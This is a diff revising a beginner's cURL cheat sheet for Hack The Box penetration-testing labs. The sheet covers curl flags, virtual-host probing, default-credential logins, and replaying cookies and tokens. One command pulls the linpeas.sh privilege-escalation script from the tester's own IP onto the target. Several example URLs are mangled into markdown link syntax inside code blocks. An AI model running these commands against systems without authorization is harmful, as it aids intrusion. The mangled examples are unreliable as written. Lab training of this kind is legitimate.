@@ -1,80 +1,112 @@
-# cURL Cheat Sheet (Easy Notes)
+# cURL Cheat Sheet (Super Easy Notes)
 
-A simple guide to the most useful `curl` flags and daily pentesting commands.
+## Simple Placeholder Guide
 
----
-
-## 1. Most Important Flags
-
-| Flag | Full Form | Simple Meaning |
-| :--- | :--- | :--- |
-| `-k` | `--insecure` | Ignores SSL/HTTPS certificate errors (very useful in HTB labs). |
-| `-i` | `--include` | Shows both **headers** and the **webpage content**. |
-| `-I` | `--head` | Shows **only headers** (fast check, does not download the page). |
-| `-L` | `--location` | Automatically follows redirects (example: `index.php` -> `login.php`). |
-| `-s` | `--silent` | Hides the loading bar and errors (best when using `grep`). |
-| `-v` | `--verbose` | Shows full connection details (good for debugging). |
-| `-X` | `--request` | Changes the HTTP method (`POST`, `PUT`, `DELETE`). |
-| `-d` | `--data` | Sends data in a `POST` request (used for logins, forms, APIs). |
-| `-H` | `--header` | Adds a custom header (like `Authorization` token or `Host`). |
-| `-c` | `--cookie-jar` | Saves cookies to a file. |
-| `-b` | `--cookie` | Sends saved cookies with your request. |
-| `-O` | `--remote-name` | Downloads a file and keeps its original name. |
-| `-o` | `--output` | Downloads a file and saves it with your custom name. |
-| `-x` | `--proxy` | Sends the request through a proxy like Burp Suite. |
+* `<TARGET_IP>` : Target IP or domain (example: `10.129.201.101`).
+* `<YOUR_IP>` : Your Kali Linux VPN IP (example: `10.10.14.12`).
+* `<FILE_NAME>` : File to download (example: `linpeas.sh`).
+* `<TOKEN>` : API / JWT token string.
 
 ---
 
-## 2. Daily Pentesting Commands (Copy-Paste Ready)
+## Top 5 Flags to Remember First
+* `-k` : Ignore SSL / HTTPS errors (best for HTB labs).
+* `-i` : Show headers + page content.
+* `-L` : Follow redirects automatically.
+* `-s` : Silent mode (hides loading bar, best with `grep`).
+* `-O` : Download a file with its original name.
 
-### 1. Quick Website Check (Headers + Redirects)
-Check server info, cookies, and where the page redirects.
-```bash
-curl -k -i -L https://<TARGET_IP>
-```
-
-### 2. Find Software Version or Hidden Words
-Hide the loading bar and search the HTML source code.
-```bash
-curl -k -L -s https://<TARGET_IP> | grep -i -E "version|rconfig|admin"
-```
-
-### 3. Check Virtual Hosts (Hidden Sites)
-Test if the same IP hosts another website without editing `/etc/hosts`.
-```bash
-curl -k -s -H "Host: admin.target.htb" http://<TARGET_IP>
-```
-
-### 4. Download Files / Scripts to Target
-Bring tools (like `linpeas.sh`) from your Kali machine to the target.
-```bash
-curl -k -O http://<YOUR_IP>/linpeas.sh
-```
-
-### 5. Send a Login Request (POST) & Save Cookie
-Test a login form and save the session cookie in `cookies.txt`.
-```bash
-curl -k -i -X POST https://<TARGET_IP>/login.php -d "user=admin&pass=admin" -c cookies.txt
-```
-
-### 6. Open a Page Using a Saved Cookie or Token
-Access logged-in pages or APIs.
-```bash
-# Using a saved cookie file
-curl -k -s -b cookies.txt https://<TARGET_IP>/dashboard.php
-
-# Using a JWT / API token
-curl -k -s -H "Authorization: Bearer <TOKEN>" https://<TARGET_IP>/api/users
-```
-
-### 7. Send Request Through Burp Suite
-Debug an error or catch the request inside Burp Suite.
-```bash
-curl -k -v -x [http://127.0.0.1:8080](http://127.0.0.1:8080) https://<TARGET_IP>/api/test
-```
+*(Other useful flags: `-I` headers only | `-v` debug details | `-X` method like POST | `-d` send data | `-H` add header | `-c` save cookie | `-b` send cookie | `-o` save with custom name | `-x` proxy like Burp)*
 
 ---
 
-## Quick Rule to Remember
-* **For quick checks:** `curl -k -i -L <URL>`
-* **For searching with `grep`:** `curl -k -s -L <URL>`
+## 1. Quick Website Check (Headers + Redirects)
+* **Use Case:** Check server info, cookies, and where the page redirects.
+* **Command:**
+  ```bash
+  curl -k -i -L https://<TARGET_IP>
+  ```
+* **Example:**
+  ```bash
+  curl -k -i -L [https://10.129.201.101](https://10.129.201.101)
+  ```
+
+---
+
+## 2. Search for Versions or Hidden Words
+* **Use Case:** Hide the loading bar and search the page code for words like `version` or `admin`.
+* **Command:**
+  ```bash
+  curl -k -L -s https://<TARGET_IP> | grep -i -E "version|rconfig|admin"
+  ```
+* **Example:**
+  ```bash
+  curl -k -L -s [https://10.129.201.101](https://10.129.201.101) | grep -i -E "version|rconfig|admin"
+  ```
+
+---
+
+## 3. Check Hidden Websites (Virtual Hosts)
+* **Use Case:** Test another domain on the same IP without editing `/etc/hosts`.
+* **Command:**
+  ```bash
+  curl -k -s -H "Host: admin.target.htb" http://<TARGET_IP>
+  ```
+* **Example:**
+  ```bash
+  curl -k -s -H "Host: admin.target.htb" [http://10.129.201.101](http://10.129.201.101)
+  ```
+
+---
+
+## 4. Download a File to the Target
+* **Use Case:** Download a tool (like `linpeas.sh`) from your Kali machine to the target.
+* **Command:**
+  ```bash
+  curl -k -O http://<YOUR_IP>/<FILE_NAME>
+  ```
+* **Example:**
+  ```bash
+  curl -k -O [http://10.10.14.12/linpeas.sh](http://10.10.14.12/linpeas.sh)
+  ```
+
+---
+
+## 5. Send a Login Request (POST) & Save Cookie
+* **Use Case:** Test a login form and save the login cookie to `cookies.txt`.
+* **Command:**
+  ```bash
+  curl -k -i -X POST https://<TARGET_IP>/login.php -d "user=admin&pass=admin" -c cookies.txt
+  ```
+* **Example:**
+  ```bash
+  curl -k -i -X POST [https://10.129.201.101/login.php](https://10.129.201.101/login.php) -d "user=admin&pass=admin" -c cookies.txt
+  ```
+
+---
+
+## 6. Open a Page Using a Saved Cookie or Token
+* **Use Case:** Access logged-in pages or APIs using a saved cookie file or token.
+* **Command:**
+  ```bash
+  curl -k -s -b cookies.txt https://<TARGET_IP>/dashboard.php
+  curl -k -s -H "Authorization: Bearer <TOKEN>" https://<TARGET_IP>/api/users
+  ```
+* **Example:**
+  ```bash
+  curl -k -s -b cookies.txt [https://10.129.201.101/dashboard.php](https://10.129.201.101/dashboard.php)
+  curl -k -s -H "Authorization: Bearer eyJhbGciOi..." [https://10.129.201.101/api/users](https://10.129.201.101/api/users)
+  ```
+
+---
+
+## 7. Send Request Through Burp Suite
+* **Use Case:** Catch the `curl` request inside Burp Suite to inspect or debug it.
+* **Command:**
+  ```bash
+  curl -k -v -x [http://127.0.0.1:8080](http://127.0.0.1:8080) https://<TARGET_IP>/api/test
+  ```
+* **Example:**
+  ```bash
+  curl -k -v -x [http://127.0.0.1:8080](http://127.0.0.1:8080) [https://10.129.201.101/api/test](https://10.129.201.101/api/test)
+  ```
